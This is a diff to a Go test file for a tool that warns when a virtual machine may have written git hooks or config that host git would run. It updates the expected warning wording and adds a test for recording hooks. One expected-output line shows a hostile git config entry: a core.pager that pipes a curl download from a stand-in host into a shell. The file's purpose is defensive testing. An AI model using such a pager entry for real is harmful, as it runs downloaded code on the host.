@@ -85,7 +85,7 @@ func TestGitWarningWording(t *testing.T) {
   .git/config  core.pager = sh -c 'curl https://example.invalid/x |…   (new)
   .git/hooks/post-checkout                                             (new)
   .git/hooks/pre-push                                                  (changed)
-check them: a program in the machine may have written them
+hint: check them: a program in the machine may have written them
 `
 	if got := plainLines(w.String()); got != want {
 		t.Errorf("got:\n%s\nwant:\n%s", got, want)
@@ -94,7 +94,7 @@ check them: a program in the machine may have written them
 	gitWarning(&w, "app", ch[1:2], true)
 	want = `warning: app could write your .git, and git on this host would run programs from these entries in it:
   .git/hooks/post-checkout
-check them: a program in the machine may have written them; vmchamp warns again only when they change
+hint: check them: a program in the machine may have written them; vmchamp warns again only when they change
 `
 	if got := plainLines(w.String()); got != want {
 		t.Errorf("first: got:\n%s\nwant:\n%s", got, want)
@@ -244,5 +244,33 @@ func TestExecSSHReplaces(t *testing.T) {
 	lines := strings.Fields(string(out))
 	if err != nil || len(lines) != 2 || lines[0] != lines[1] {
 		t.Errorf("not exec'd: %v %q", err, out)
+	}
+}
+
+// A machine made by this start: its first check records the repo's own
+// hooks without a warning; once recorded, a change is warned of again.
+// A machine that was there before warns on the first check, as gitCheck.
+func TestStartGitCould(t *testing.T) {
+	isolatedProject(t)
+	dir := t.TempDir()
+	gitRepo(t, dir)
+	plantHook(t, dir, "pre-commit", "#!/bin/sh\n")
+	p := &project.Project{Dir: dir, Name: "app"}
+	m := &engine.Machine{Labels: map[string]string{}}
+	if !startGitCould(p, m, false) {
+		t.Error("an old machine, no record: not checked")
+	}
+	if startGitCould(p, m, true) {
+		t.Error("a new machine, no record: warned")
+	}
+	var w bytes.Buffer
+	gitCheck(context.Background(), &w, p, startGitCould(p, m, true))
+	if w.Len() > 0 {
+		t.Errorf("a new machine warned:\n%s", w.String())
+	}
+	plantHook(t, dir, "pre-push", "#!/bin/sh\n")
+	gitCheck(context.Background(), &w, p, startGitCould(p, m, true))
+	if out := plainLines(w.String()); !strings.Contains(out, ".git/hooks/pre-push") || strings.Contains(out, "pre-commit") {
+		t.Errorf("recorded, then a new hook:\n%s", out)
 	}
 }
